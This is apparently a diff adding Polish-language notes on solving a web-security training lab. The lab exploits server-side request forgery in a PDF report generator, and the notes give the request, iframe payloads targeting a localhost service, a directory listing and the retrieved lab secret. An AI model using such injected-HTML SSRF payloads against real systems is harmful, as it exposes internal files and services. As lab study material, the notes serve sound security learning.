@@ -431,3 +431,49 @@ Mode:Smart
 Effort:High
 Feedback
 
+__________
+
+SSRF w generatorze PDF
+Podatny endpoint:
+
+POST /admin_controls/download-report HTTP/2
+Host: 0aef005f037c2943808a59ad00fb00b1.web-security-academy.net
+Cookie: session=SESJA_ADMINISTRATORA; _lab=AKTUALNE_LAB
+Content-Type: application/json
+Pierwszy payload z pełną ścieżką:
+
+{
+  "table-html": "<iframe src=\"http://localhost:6566/home/carlos/secret\"></iframe>"
+}
+zwracał w PDF-ie:
+
+Not Found
+Następnie wyświetlenie katalogu:
+
+{
+  "table-html": "<html><body><iframe style=\"width:100%;height:1400px\" src=\"http://localhost:6566/\"></iframe></body></html>"
+}
+pokazało:
+
+Index of /
+
+.bash_logout
+.bashrc
+.profile
+secret
+xvfb.err
+.cache
+To oznacza, że usługa na porcie 6566 mapuje /home/carlos bezpośrednio jako /.
+
+Końcowy payload:
+
+{
+  "table-html": "<html><body><iframe style=\"width:100%;height:500px\" src=\"http://localhost:6566/secret\"></iframe></body></html>"
+}
+Odpowiedź ma typ:
+
+Content-Type: application/pdf
+Po otwarciu PDF-a otrzymaliśmy:
+
+solution-3X29WWPqaEIjVMl4H76pTJLonXTclKIq
+Ten sekret został następnie wysłany przez Submit solution.
